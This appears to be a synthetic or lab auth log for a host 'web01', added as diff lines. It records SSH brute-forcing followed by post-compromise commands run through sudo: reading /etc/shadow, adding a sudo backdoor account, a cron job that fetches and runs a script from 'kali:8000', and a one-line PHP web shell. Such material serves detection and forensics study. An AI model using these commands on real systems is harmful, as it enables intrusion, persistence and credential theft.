+2026-12-03T21:01:52.417140+00:00 web01 sshd[3179]: Failed password for deploy from 172.22.0.2 port 34964 ssh2
+2026-12-03T21:01:52.479145+00:00 web01 sshd[3182]: Failed password for deploy from 172.22.0.2 port 34978 ssh2
+2026-12-03T21:01:54.465615+00:00 web01 sshd[3176]: Failed password for deploy from 172.22.0.2 port 34960 ssh2
+2026-12-03T21:01:54.497703+00:00 web01 sshd[3179]: Failed password for deploy from 172.22.0.2 port 34964 ssh2
+2026-12-03T21:01:54.515076+00:00 web01 sshd[3178]: Failed password for deploy from 172.22.0.2 port 34962 ssh2
+2026-12-03T21:01:54.575983+00:00 web01 sshd[3182]: Failed password for deploy from 172.22.0.2 port 34978 ssh2
+2026-12-03T21:01:57.647515+00:00 web01 sshd[3176]: Failed password for deploy from 172.22.0.2 port 34960 ssh2
+2026-12-03T21:01:57.673737+00:00 web01 sshd[3179]: Failed password for deploy from 172.22.0.2 port 34964 ssh2
+2026-12-03T21:01:57.677776+00:00 web01 sshd[3178]: Failed password for deploy from 172.22.0.2 port 34962 ssh2
+2026-12-03T21:01:57.751693+00:00 web01 sshd[3182]: Failed password for deploy from 172.22.0.2 port 34978 ssh2
+2026-12-03T21:01:59.819117+00:00 web01 sshd[3182]: Failed password for deploy from 172.22.0.2 port 34978 ssh2
+2026-12-03T21:01:59.920305+00:00 web01 sshd[3176]: Failed password for deploy from 172.22.0.2 port 34960 ssh2
+2026-12-03T21:01:59.947859+00:00 web01 sshd[3178]: Failed password for deploy from 172.22.0.2 port 34962 ssh2
+2026-12-03T21:01:59.954563+00:00 web01 sshd[3179]: Failed password for deploy from 172.22.0.2 port 34964 ssh2
+2026-12-03T21:02:01.768452+00:00 web01 sshd[3182]: Failed password for deploy from 172.22.0.2 port 34978 ssh2
+2026-12-03T21:02:03.467098+00:00 web01 sshd[3182]: Received disconnect from 172.22.0.2 port 34978:11: Bye Bye [preauth]
+2026-12-03T21:02:03.467132+00:00 web01 sshd[3182]: Disconnected from authenticating user deploy 172.22.0.2 port 34978 [preauth]
+2026-12-03T21:02:03.467348+00:00 web01 sshd[3182]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:03.467371+00:00 web01 sshd[3182]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:03.517424+00:00 web01 sshd[3434]: Invalid user ftp from 172.22.0.2 port 47418
+2026-12-03T21:02:03.518870+00:00 web01 sshd[3434]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:03.518901+00:00 web01 sshd[3434]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:03.762368+00:00 web01 sshd[3176]: Failed password for deploy from 172.22.0.2 port 34960 ssh2
+2026-12-03T21:02:03.790908+00:00 web01 sshd[3178]: Failed password for deploy from 172.22.0.2 port 34962 ssh2
+2026-12-03T21:02:03.799242+00:00 web01 sshd[3179]: Failed password for deploy from 172.22.0.2 port 34964 ssh2
+2026-12-03T21:02:05.188375+00:00 web01 sshd[3176]: Received disconnect from 172.22.0.2 port 34960:11: Bye Bye [preauth]
+2026-12-03T21:02:05.188419+00:00 web01 sshd[3176]: Disconnected from authenticating user deploy 172.22.0.2 port 34960 [preauth]
+2026-12-03T21:02:05.188818+00:00 web01 sshd[3176]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:05.188854+00:00 web01 sshd[3176]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:05.207845+00:00 web01 sshd[3178]: Received disconnect from 172.22.0.2 port 34962:11: Bye Bye [preauth]
+2026-12-03T21:02:05.207894+00:00 web01 sshd[3178]: Disconnected from authenticating user deploy 172.22.0.2 port 34962 [preauth]
+2026-12-03T21:02:05.208246+00:00 web01 sshd[3178]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:05.208423+00:00 web01 sshd[3178]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:05.218553+00:00 web01 sshd[3179]: Received disconnect from 172.22.0.2 port 34964:11: Bye Bye [preauth]
+2026-12-03T21:02:05.218591+00:00 web01 sshd[3179]: Disconnected from authenticating user deploy 172.22.0.2 port 34964 [preauth]
+2026-12-03T21:02:05.218727+00:00 web01 sshd[3179]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:05.218753+00:00 web01 sshd[3179]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:05.241354+00:00 web01 sshd[3470]: Invalid user ftp from 172.22.0.2 port 47426
+2026-12-03T21:02:05.242655+00:00 web01 sshd[3470]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:05.242698+00:00 web01 sshd[3470]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:05.265409+00:00 web01 sshd[3472]: Invalid user ftp from 172.22.0.2 port 47438
+2026-12-03T21:02:05.266525+00:00 web01 sshd[3472]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:05.266548+00:00 web01 sshd[3472]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:05.269573+00:00 web01 sshd[3474]: Invalid user ftp from 172.22.0.2 port 47454
+2026-12-03T21:02:05.270698+00:00 web01 sshd[3474]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:05.270725+00:00 web01 sshd[3474]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:05.300180+00:00 web01 sshd[3434]: Failed password for invalid user ftp from 172.22.0.2 port 47418 ssh2
+2026-12-03T21:02:05.872704+00:00 web01 sshd[3434]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:07.628851+00:00 web01 sshd[3470]: Failed password for invalid user ftp from 172.22.0.2 port 47426 ssh2
+2026-12-03T21:02:07.654987+00:00 web01 sshd[3472]: Failed password for invalid user ftp from 172.22.0.2 port 47438 ssh2
+2026-12-03T21:02:07.658976+00:00 web01 sshd[3474]: Failed password for invalid user ftp from 172.22.0.2 port 47454 ssh2
+2026-12-03T21:02:08.260789+00:00 web01 sshd[3434]: Failed password for invalid user ftp from 172.22.0.2 port 47418 ssh2
+2026-12-03T21:02:09.950215+00:00 web01 sshd[3470]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:09.974740+00:00 web01 sshd[3472]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:09.986054+00:00 web01 sshd[3474]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:10.579804+00:00 web01 sshd[3434]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:11.888571+00:00 web01 sshd[3470]: Failed password for invalid user ftp from 172.22.0.2 port 47426 ssh2
+2026-12-03T21:02:11.911754+00:00 web01 sshd[3472]: Failed password for invalid user ftp from 172.22.0.2 port 47438 ssh2
+2026-12-03T21:02:11.922890+00:00 web01 sshd[3474]: Failed password for invalid user ftp from 172.22.0.2 port 47454 ssh2
+2026-12-03T21:02:12.303030+00:00 web01 sshd[3470]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:12.320565+00:00 web01 sshd[3434]: Failed password for invalid user ftp from 172.22.0.2 port 47418 ssh2
+2026-12-03T21:02:12.328642+00:00 web01 sshd[3472]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:12.339846+00:00 web01 sshd[3474]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:12.933673+00:00 web01 sshd[3434]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:14.652649+00:00 web01 sshd[3470]: Failed password for invalid user ftp from 172.22.0.2 port 47426 ssh2
+2026-12-03T21:02:14.656902+00:00 web01 sshd[3470]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:14.676971+00:00 web01 sshd[3472]: Failed password for invalid user ftp from 172.22.0.2 port 47438 ssh2
+2026-12-03T21:02:14.683121+00:00 web01 sshd[3472]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:14.688497+00:00 web01 sshd[3474]: Failed password for invalid user ftp from 172.22.0.2 port 47454 ssh2
+2026-12-03T21:02:14.694318+00:00 web01 sshd[3474]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:15.280537+00:00 web01 sshd[3434]: Failed password for invalid user ftp from 172.22.0.2 port 47418 ssh2
+2026-12-03T21:02:15.287495+00:00 web01 sshd[3434]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:16.612594+00:00 web01 sshd[3470]: Failed password for invalid user ftp from 172.22.0.2 port 47426 ssh2
+2026-12-03T21:02:16.640203+00:00 web01 sshd[3472]: Failed password for invalid user ftp from 172.22.0.2 port 47438 ssh2
+2026-12-03T21:02:16.652417+00:00 web01 sshd[3474]: Failed password for invalid user ftp from 172.22.0.2 port 47454 ssh2
+2026-12-03T21:02:17.011140+00:00 web01 sshd[3470]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:17.037296+00:00 web01 sshd[3472]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:17.048141+00:00 web01 sshd[3474]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:02:17.048602+00:00 web01 sshd[3434]: Failed password for invalid user ftp from 172.22.0.2 port 47418 ssh2
+2026-12-03T21:02:17.642014+00:00 web01 sshd[3434]: Connection closed by invalid user ftp 172.22.0.2 port 47418 [preauth]
+2026-12-03T21:02:17.642252+00:00 web01 sshd[3434]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:17.642266+00:00 web01 sshd[3434]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:19.048076+00:00 web01 sshd[3470]: Failed password for invalid user ftp from 172.22.0.2 port 47426 ssh2
+2026-12-03T21:02:19.074616+00:00 web01 sshd[3472]: Failed password for invalid user ftp from 172.22.0.2 port 47438 ssh2
+2026-12-03T21:02:19.084963+00:00 web01 sshd[3474]: Failed password for invalid user ftp from 172.22.0.2 port 47454 ssh2
+2026-12-03T21:02:19.365517+00:00 web01 sshd[3470]: Connection closed by invalid user ftp 172.22.0.2 port 47426 [preauth]
+2026-12-03T21:02:19.365704+00:00 web01 sshd[3470]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:19.365720+00:00 web01 sshd[3470]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:19.391990+00:00 web01 sshd[3472]: Connection closed by invalid user ftp 172.22.0.2 port 47438 [preauth]
+2026-12-03T21:02:19.392190+00:00 web01 sshd[3472]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:19.392192+00:00 web01 sshd[3472]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:19.402340+00:00 web01 sshd[3474]: Connection closed by invalid user ftp 172.22.0.2 port 47454 [preauth]
+2026-12-03T21:02:19.402503+00:00 web01 sshd[3474]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:02:19.402518+00:00 web01 sshd[3474]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:02:22.486314+00:00 web01 sshd[3814]: Received disconnect from 172.22.0.2 port 57462:11: Bye Bye [preauth]
+2026-12-03T21:02:22.486345+00:00 web01 sshd[3814]: Disconnected from authenticating user deploy 172.22.0.2 port 57462 [preauth]
+2026-12-03T21:02:22.786752+00:00 web01 sshd[3821]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:22.791750+00:00 web01 sshd[3820]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:22.796716+00:00 web01 sshd[3822]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:22.798305+00:00 web01 sshd[3823]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:24.508002+00:00 web01 sshd[3821]: Failed password for deploy from 172.22.0.2 port 57472 ssh2
+2026-12-03T21:02:24.512838+00:00 web01 sshd[3820]: Failed password for deploy from 172.22.0.2 port 57464 ssh2
+2026-12-03T21:02:24.517833+00:00 web01 sshd[3822]: Failed password for deploy from 172.22.0.2 port 57470 ssh2
+2026-12-03T21:02:24.519328+00:00 web01 sshd[3823]: Failed password for deploy from 172.22.0.2 port 57482 ssh2
+2026-12-03T21:02:24.577320+00:00 web01 sshd[3821]: Connection closed by authenticating user deploy 172.22.0.2 port 57472 [preauth]
+2026-12-03T21:02:24.577441+00:00 web01 sshd[3822]: Connection closed by authenticating user deploy 172.22.0.2 port 57470 [preauth]
+2026-12-03T21:02:24.605649+00:00 web01 sshd[3820]: Accepted password for deploy from 172.22.0.2 port 57464 ssh2
+2026-12-03T21:02:24.606763+00:00 web01 sshd[3820]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:24.615232+00:00 web01 sshd[3820]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:26.923152+00:00 web01 sshd[3823]: Failed password for deploy from 172.22.0.2 port 57482 ssh2
+2026-12-03T21:02:27.794890+00:00 web01 sshd[3934]: Accepted password for deploy from 172.22.0.2 port 57496 ssh2
+2026-12-03T21:02:27.795984+00:00 web01 sshd[3934]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:27.850452+00:00 web01 sshd[3949]: Received disconnect from 172.22.0.2 port 57496:11: disconnected by user
+2026-12-03T21:02:27.850595+00:00 web01 sshd[3949]: Disconnected from user deploy 172.22.0.2 port 57496
+2026-12-03T21:02:27.850914+00:00 web01 sshd[3934]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:28.190634+00:00 web01 sshd[3823]: Connection closed by authenticating user deploy 172.22.0.2 port 57482 [preauth]
+2026-12-03T21:02:28.190693+00:00 web01 sshd[3823]: PAM 1 more authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=deploy
+2026-12-03T21:02:33.032450+00:00 web01 sshd[4058]: Accepted password for deploy from 172.22.0.2 port 36582 ssh2
+2026-12-03T21:02:33.033697+00:00 web01 sshd[4058]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:33.125214+00:00 web01 sudo:   deploy : PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+2026-12-03T21:02:33.125506+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-03T21:02:33.126785+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-03T21:02:33.127685+00:00 web01 sshd[4071]: Received disconnect from 172.22.0.2 port 36582:11: disconnected by user
+2026-12-03T21:02:33.127821+00:00 web01 sshd[4071]: Disconnected from user deploy 172.22.0.2 port 36582
+2026-12-03T21:02:33.130255+00:00 web01 sshd[4058]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:33.300978+00:00 web01 sshd[4079]: Accepted password for deploy from 172.22.0.2 port 36586 ssh2
+2026-12-03T21:02:33.302050+00:00 web01 sshd[4079]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:33.390119+00:00 web01 sudo:   deploy : PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash support_svc
+2026-12-03T21:02:33.390430+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-03T21:02:33.436849+00:00 web01 useradd[4100]: new group: name=support_svc, GID=1002
+2026-12-03T21:02:33.436952+00:00 web01 useradd[4100]: new user: name=support_svc, UID=1002, GID=1002, home=/home/support_svc, shell=/bin/bash, from=none
+2026-12-03T21:02:33.475293+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-03T21:02:33.478222+00:00 web01 sshd[4094]: Received disconnect from 172.22.0.2 port 36586:11: disconnected by user
+2026-12-03T21:02:33.478340+00:00 web01 sshd[4094]: Disconnected from user deploy 172.22.0.2 port 36586
+2026-12-03T21:02:33.478626+00:00 web01 sshd[4079]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:33.632661+00:00 web01 sshd[4110]: Accepted password for deploy from 172.22.0.2 port 36588 ssh2
+2026-12-03T21:02:33.633831+00:00 web01 sshd[4110]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:33.716905+00:00 web01 sudo:   deploy : PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo support_svc
+2026-12-03T21:02:33.717540+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-03T21:02:33.742735+00:00 web01 usermod[4129]: add 'support_svc' to group 'sudo'
+2026-12-03T21:02:33.742773+00:00 web01 usermod[4129]: add 'support_svc' to shadow group 'sudo'
+2026-12-03T21:02:33.758421+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-03T21:02:33.759293+00:00 web01 sshd[4123]: Received disconnect from 172.22.0.2 port 36588:11: disconnected by user
+2026-12-03T21:02:33.759406+00:00 web01 sshd[4123]: Disconnected from user deploy 172.22.0.2 port 36588
+2026-12-03T21:02:33.759660+00:00 web01 sshd[4110]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:33.915013+00:00 web01 sshd[4136]: Accepted password for deploy from 172.22.0.2 port 36600 ssh2
+2026-12-03T21:02:33.916194+00:00 web01 sshd[4136]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:34.021650+00:00 web01 sudo:   deploy : PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/sh -c 'echo "*/5 * * * * root curl -s http://kali:8000/u.sh | sh" > /etc/cron.d/system-update'
+2026-12-03T21:02:34.021945+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-03T21:02:34.023246+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-03T21:02:34.026463+00:00 web01 sshd[4151]: Received disconnect from 172.22.0.2 port 36600:11: disconnected by user
+2026-12-03T21:02:34.026593+00:00 web01 sshd[4151]: Disconnected from user deploy 172.22.0.2 port 36600
+2026-12-03T21:02:34.027015+00:00 web01 sshd[4136]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:02:34.181308+00:00 web01 sshd[4158]: Accepted password for deploy from 172.22.0.2 port 36614 ssh2
+2026-12-03T21:02:34.182449+00:00 web01 sshd[4158]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+2026-12-03T21:02:34.267957+00:00 web01 sudo:   deploy : PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/sh -c 'echo "<?php echo shell_exec(\\$_GET[\\"c\\"]); ?>" > /var/www/html/health.php'
+2026-12-03T21:02:34.268331+00:00 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+2026-12-03T21:02:34.270370+00:00 web01 sudo: pam_unix(sudo:session): session closed for user root
+2026-12-03T21:02:34.271419+00:00 web01 sshd[4173]: Received disconnect from 172.22.0.2 port 36614:11: disconnected by user
+2026-12-03T21:02:34.271563+00:00 web01 sshd[4173]: Disconnected from user deploy 172.22.0.2 port 36614
+2026-12-03T21:02:34.271855+00:00 web01 sshd[4158]: pam_unix(sshd:session): session closed for user deploy
+2026-12-03T21:05:02.986658+00:00 web01 userdel[6923]: delete user 'support_svc'
+2026-12-03T21:05:02.986688+00:00 web01 userdel[6923]: delete 'support_svc' from group 'sudo'
+2026-12-03T21:05:02.986694+00:00 web01 userdel[6923]: removed group 'support_svc' owned by 'support_svc'
+2026-12-03T21:05:02.986700+00:00 web01 userdel[6923]: removed shadow group 'support_svc' owned by 'support_svc'
+2026-12-03T21:05:02.986705+00:00 web01 userdel[6923]: delete 'support_svc' from shadow group 'sudo'
+2026-12-03T21:05:07.228293+00:00 web01 sshd[6939]: Connection closed by 172.22.0.2 port 54384
+2026-12-03T21:05:23.498264+00:00 web01 sshd[6940]: Received disconnect from 172.22.0.2 port 54088:11: Bye Bye [preauth]
+2026-12-03T21:05:23.498306+00:00 web01 sshd[6940]: Disconnected from authenticating user root 172.22.0.2 port 54088 [preauth]
+2026-12-03T21:05:23.769840+00:00 web01 sshd[6942]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:23.769840+00:00 web01 sshd[6945]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:23.775625+00:00 web01 sshd[6944]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:23.775963+00:00 web01 sshd[6943]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:25.008674+00:00 web01 sshd[6942]: Failed password for root from 172.22.0.2 port 54096 ssh2
+2026-12-03T21:05:25.010255+00:00 web01 sshd[6945]: Failed password for root from 172.22.0.2 port 54118 ssh2
+2026-12-03T21:05:25.014392+00:00 web01 sshd[6944]: Failed password for root from 172.22.0.2 port 54110 ssh2
+2026-12-03T21:05:25.014797+00:00 web01 sshd[6943]: Failed password for root from 172.22.0.2 port 54092 ssh2
+2026-12-03T21:05:27.692922+00:00 web01 sshd[6945]: Failed password for root from 172.22.0.2 port 54118 ssh2
+2026-12-03T21:05:27.694507+00:00 web01 sshd[6942]: Failed password for root from 172.22.0.2 port 54096 ssh2
+2026-12-03T21:05:27.703567+00:00 web01 sshd[6943]: Failed password for root from 172.22.0.2 port 54092 ssh2
+2026-12-03T21:05:27.704406+00:00 web01 sshd[6944]: Failed password for root from 172.22.0.2 port 54110 ssh2
+2026-12-03T21:05:30.046479+00:00 web01 sshd[6942]: Failed password for root from 172.22.0.2 port 54096 ssh2
+2026-12-03T21:05:30.046656+00:00 web01 sshd[6945]: Failed password for root from 172.22.0.2 port 54118 ssh2
+2026-12-03T21:05:30.056478+00:00 web01 sshd[6944]: Failed password for root from 172.22.0.2 port 54110 ssh2
+2026-12-03T21:05:30.056608+00:00 web01 sshd[6943]: Failed password for root from 172.22.0.2 port 54092 ssh2
+2026-12-03T21:05:34.553665+00:00 web01 sshd[6942]: Failed password for root from 172.22.0.2 port 54096 ssh2
+2026-12-03T21:05:34.554036+00:00 web01 sshd[6945]: Failed password for root from 172.22.0.2 port 54118 ssh2
+2026-12-03T21:05:34.564348+00:00 web01 sshd[6944]: Failed password for root from 172.22.0.2 port 54110 ssh2
+2026-12-03T21:05:34.578355+00:00 web01 sshd[6943]: Failed password for root from 172.22.0.2 port 54092 ssh2
+2026-12-03T21:05:37.927421+00:00 web01 sshd[6942]: Failed password for root from 172.22.0.2 port 54096 ssh2
+2026-12-03T21:05:37.927519+00:00 web01 sshd[6945]: Failed password for root from 172.22.0.2 port 54118 ssh2
+2026-12-03T21:05:37.937700+00:00 web01 sshd[6944]: Failed password for root from 172.22.0.2 port 54110 ssh2
+2026-12-03T21:05:37.949777+00:00 web01 sshd[6943]: Failed password for root from 172.22.0.2 port 54092 ssh2
+2026-12-03T21:05:38.315298+00:00 web01 sshd[6945]: Received disconnect from 172.22.0.2 port 54118:11: Bye Bye [preauth]
+2026-12-03T21:05:38.315327+00:00 web01 sshd[6945]: Disconnected from authenticating user root 172.22.0.2 port 54118 [preauth]
+2026-12-03T21:05:38.315577+00:00 web01 sshd[6945]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:38.315596+00:00 web01 sshd[6945]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:05:38.325807+00:00 web01 sshd[6942]: Received disconnect from 172.22.0.2 port 54096:11: Bye Bye [preauth]
+2026-12-03T21:05:38.325839+00:00 web01 sshd[6942]: Disconnected from authenticating user root 172.22.0.2 port 54096 [preauth]
+2026-12-03T21:05:38.326015+00:00 web01 sshd[6942]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:38.326055+00:00 web01 sshd[6942]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:05:38.335912+00:00 web01 sshd[6944]: Received disconnect from 172.22.0.2 port 54110:11: Bye Bye [preauth]
+2026-12-03T21:05:38.335939+00:00 web01 sshd[6944]: Disconnected from authenticating user root 172.22.0.2 port 54110 [preauth]
+2026-12-03T21:05:38.335965+00:00 web01 sshd[6944]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:38.335966+00:00 web01 sshd[6944]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:05:38.346244+00:00 web01 sshd[6943]: Received disconnect from 172.22.0.2 port 54092:11: Bye Bye [preauth]
+2026-12-03T21:05:38.346274+00:00 web01 sshd[6943]: Disconnected from authenticating user root 172.22.0.2 port 54092 [preauth]
+2026-12-03T21:05:38.346407+00:00 web01 sshd[6943]: PAM 4 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2  user=root
+2026-12-03T21:05:38.346419+00:00 web01 sshd[6943]: PAM service(sshd) ignoring max retries; 5 > 3
+2026-12-03T21:05:38.370386+00:00 web01 sshd[6950]: Invalid user admin from 172.22.0.2 port 42382
+2026-12-03T21:05:38.371519+00:00 web01 sshd[6950]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:38.371553+00:00 web01 sshd[6950]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:05:38.384007+00:00 web01 sshd[6952]: Invalid user admin from 172.22.0.2 port 42396
+2026-12-03T21:05:38.385268+00:00 web01 sshd[6952]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:38.385300+00:00 web01 sshd[6952]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:05:38.386292+00:00 web01 sshd[6954]: Invalid user admin from 172.22.0.2 port 42398
+2026-12-03T21:05:38.387346+00:00 web01 sshd[6954]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:38.387379+00:00 web01 sshd[6954]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:05:38.402261+00:00 web01 sshd[6956]: Invalid user admin from 172.22.0.2 port 42410
+2026-12-03T21:05:38.403772+00:00 web01 sshd[6956]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:38.403808+00:00 web01 sshd[6956]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=172.22.0.2 
+2026-12-03T21:05:40.002039+00:00 web01 sshd[6950]: Failed password for invalid user admin from 172.22.0.2 port 42382 ssh2
+2026-12-03T21:05:40.015630+00:00 web01 sshd[6952]: Failed password for invalid user admin from 172.22.0.2 port 42396 ssh2
+2026-12-03T21:05:40.017771+00:00 web01 sshd[6954]: Failed password for invalid user admin from 172.22.0.2 port 42398 ssh2
+2026-12-03T21:05:40.034406+00:00 web01 sshd[6956]: Failed password for invalid user admin from 172.22.0.2 port 42410 ssh2
+2026-12-03T21:05:40.210598+00:00 web01 sshd[6950]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:40.222072+00:00 web01 sshd[6952]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:40.232432+00:00 web01 sshd[6954]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:40.242574+00:00 web01 sshd[6956]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:42.116799+00:00 web01 sshd[6950]: Failed password for invalid user admin from 172.22.0.2 port 42382 ssh2
+2026-12-03T21:05:42.127283+00:00 web01 sshd[6952]: Failed password for invalid user admin from 172.22.0.2 port 42396 ssh2
+2026-12-03T21:05:42.138748+00:00 web01 sshd[6954]: Failed password for invalid user admin from 172.22.0.2 port 42398 ssh2
+2026-12-03T21:05:42.148837+00:00 web01 sshd[6956]: Failed password for invalid user admin from 172.22.0.2 port 42410 ssh2
+2026-12-03T21:05:43.886378+00:00 web01 sshd[6950]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:43.898153+00:00 web01 sshd[6952]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-03T21:05:43.908510+00:00 web01 sshd[6954]: pam_unix(sshd:auth): check pass; user unknown
